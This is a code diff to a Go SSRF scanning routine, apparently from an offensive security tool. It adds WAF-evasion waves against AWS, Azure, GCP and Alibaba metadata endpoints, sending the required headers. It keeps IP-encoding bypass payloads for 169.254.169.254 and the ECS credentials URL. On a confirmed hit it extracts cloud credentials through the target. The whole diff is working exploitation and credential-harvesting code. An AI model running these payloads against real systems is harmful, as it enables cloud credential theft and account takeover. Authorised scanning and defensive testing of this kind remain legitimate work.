@@ -12,7 +12,10 @@ import (
 	"github.com/Autumn-27/artex/payload"
 )
 
-var reK8sJWT = regexp.MustCompile(`eyJ[A-Za-z0-9_-]{15,}\.eyJ[A-Za-z0-9_-]{15,}\.[A-Za-z0-9_-]{15,}`)
+var (
+	reK8sJWT = regexp.MustCompile(`eyJ[A-Za-z0-9_-]{15,}\.eyJ[A-Za-z0-9_-]{15,}\.[A-Za-z0-9_-]{15,}`)
+	reAWSAMI = regexp.MustCompile(`(?i)\bami-[0-9a-f]{8,17}\b`)
+)
 
 // SSRFOOB 是外带回连的接入面：工具层用 listener.Manager 实现它（起临时监听、
 // 按超时查会话 Preview 是否含 token），validators 包保持纯函数。
@@ -77,6 +80,23 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 				}
 			}
 		}
+		for _, alt := range oob.AltBases {
+			alt = strings.TrimSpace(alt)
+			if alt == "" {
+				continue
+			}
+			altPayload := alt
+			if (strings.HasPrefix(alt, "http://") || strings.HasPrefix(alt, "https://")) && !strings.Contains(alt, token) {
+				altPayload = strings.TrimRight(alt, "/") + "/" + token
+			}
+			stA, _, _, _, _ := doSpecProbe(ctx, client, targetURL, param, altPayload, spec)
+			if stA == http.StatusTooManyRequests {
+				rateLimited = true
+			}
+			if isWAFBlockStatus(stA) {
+				wafBlocked = true
+			}
+		}
 		for _, cp := range spec.CustomPayloads {
 			if cp != "" {
 				_, _, _, _, _ = doSpecProbe(ctx, client, targetURL, param, strings.ReplaceAll(cp, "__OAST_URL__", oobURL), spec)
@@ -134,11 +154,11 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 
 	// 3) 云元数据与 IP 编码绕过矩阵
 	metaProbes := []respProbe{
-		{"meta_aws", "http://169.254.169.254/latest/meta-data/", []string{"ami-", "instance-id", "iam/security-credentials"}},
-		{"meta_aws_hex", "http://0xa9fea9fe/latest/meta-data/", []string{"ami-", "instance-id", "iam/security-credentials"}},
-		{"meta_aws_octal", "http://0251.0376.0251.0376/latest/meta-data/", []string{"ami-", "instance-id", "iam/security-credentials"}},
-		{"meta_aws_dword", "http://2852039166/latest/meta-data/", []string{"ami-", "instance-id", "iam/security-credentials"}},
-		{"meta_aws_ipv6", "http://[::ffff:169.254.169.254]/latest/meta-data/", []string{"ami-", "instance-id", "iam/security-credentials"}},
+		{"meta_aws", "http://169.254.169.254/latest/meta-data/", []string{"instance-id", "iam/security-credentials"}},
+		{"meta_aws_hex", "http://0xa9fea9fe/latest/meta-data/", []string{"instance-id", "iam/security-credentials"}},
+		{"meta_aws_octal", "http://0251.0376.0251.0376/latest/meta-data/", []string{"instance-id", "iam/security-credentials"}},
+		{"meta_aws_dword", "http://2852039166/latest/meta-data/", []string{"instance-id", "iam/security-credentials"}},
+		{"meta_aws_ipv6", "http://[::ffff:169.254.169.254]/latest/meta-data/", []string{"instance-id", "iam/security-credentials"}},
 		{"meta_ecs", "http://169.254.170.2/v2/credentials/", []string{"AccessKeyId", "SecretAccessKey", "RoleArn"}},
 		{"meta_gcp", "http://metadata.google.internal/computeMetadata/v1/", []string{`"projectId"`, `"numericProjectId"`, "service-accounts/"}},
 		{"meta_azure", "http://169.254.169.254/metadata/instance?api-version=2021-02-01", []string{`"subscriptionId"`, `"vmId"`}},
@@ -170,7 +190,8 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 				jwtMatch := reK8sJWT.FindString(body)
 				hit = jwtMatch != "" && !strings.Contains(baseBody, jwtMatch)
 			} else {
-				hit = firstDifferentialHit(baseBody, body, mp.value, mp.signals) != ""
+				hit = firstDifferentialHit(baseBody, body, mp.value, mp.signals) != "" ||
+					(strings.HasPrefix(mp.name, "meta_aws") && reAWSAMI.MatchString(body) && !reAWSAMI.MatchString(baseBody))
 			}
 		}
 		probes = append(probes, ProbeResult{
@@ -193,19 +214,42 @@ func RunSSRF(ctx context.Context, client *http.Client, targetURL, param, token s
 	if wafBlocked {
 		maxWaves := maxWaveCount(spec.AdaptiveWAFWaves, 1)
 		seenSSRF := map[string]bool{}
+		wafMetaTargets := []struct {
+			base    string
+			hdrs    map[string]string
+			signals []string
+			vendor  string
+		}{
+			{"http://169.254.169.254/latest/meta-data/", nil, []string{"instance-id", "iam/security-credentials", "root:x:0:0"}, "aws"},
+			{"http://169.254.169.254/metadata/instance?api-version=2021-02-01", map[string]string{"Metadata": "true"}, []string{`"subscriptionId"`, `"vmId"`}, "azure"},
+			{"http://metadata.google.internal/computeMetadata/v1/", map[string]string{"Metadata-Flavor": "Google"}, []string{`"projectId"`, `"numericProjectId"`, "service-accounts/"}, "gcp"},
+			{"http://100.100.100.200/latest/meta-data/", nil, []string{"instance-id", "ram/security-credentials", "owner-account-id"}, "alibaba"},
+		}
 		for wave := 0; wave < maxWaves; wave++ {
-			for _, av := range adaptiveWAFPayloadsWave("ssrf", spec, token, "http://169.254.169.254/latest/meta-data/", wave, seenSSRF) {
-				st, body, _, _, err := doSpecProbe(ctx, client, targetURL, param, av, spec)
-				if st == http.StatusTooManyRequests {
-					rateLimited = true
+			for _, mt := range wafMetaTargets {
+				pSpec := spec
+				if len(mt.hdrs) > 0 {
+					pSpec = withBypassHeaders(spec, mt.hdrs)
 				}
-				hit := err == nil && firstDifferentialHit(baseBody, body, av, []string{"ami-", "instance-id", "iam/security-credentials", "root:x:0:0"}) != ""
-				probes = append(probes, ProbeResult{
-					Name: "ssrf_waf_bypass", Injected: av, Hit: hit,
-					Detail: verdictText(hit, "WAF 自适应 SSRF 变体命中内网/云元数据", "WAF SSRF 变体未命中"),
-				})
-				if hit {
-					return finalizeResultFlags(joinProbes("ssrf", token, probes, "WAF bypass SSRF confirmed"), wafBlocked, rateLimited)
+				for _, av := range adaptiveWAFPayloadsWave("ssrf", pSpec, token, mt.base, wave, seenSSRF) {
+					st, body, _, _, err := doSpecProbe(ctx, client, targetURL, param, av, pSpec)
+					if st == http.StatusTooManyRequests {
+						rateLimited = true
+					}
+					hit := err == nil && !strings.Contains(body, av) &&
+						(firstDifferentialHit(baseBody, body, av, mt.signals) != "" ||
+							(reAWSAMI.MatchString(body) && !reAWSAMI.MatchString(baseBody)))
+					probes = append(probes, ProbeResult{
+						Name: "ssrf_waf_bypass", Injected: av, Hit: hit,
+						Detail: verdictText(hit, "WAF 自适应 SSRF 变体命中内网/云元数据", "WAF SSRF 变体未命中"),
+					})
+					if hit {
+						r := joinProbes("ssrf", token, probes, "WAF bypass SSRF confirmed")
+						if creds := ProbeCloudMetaViaTarget(ctx, client, targetURL, param, av, mt.vendor, pSpec); len(creds) > 0 {
+							r.Credentials = creds
+						}
+						return finalizeResultFlags(r, wafBlocked, rateLimited)
+					}
 				}
 			}
 		}
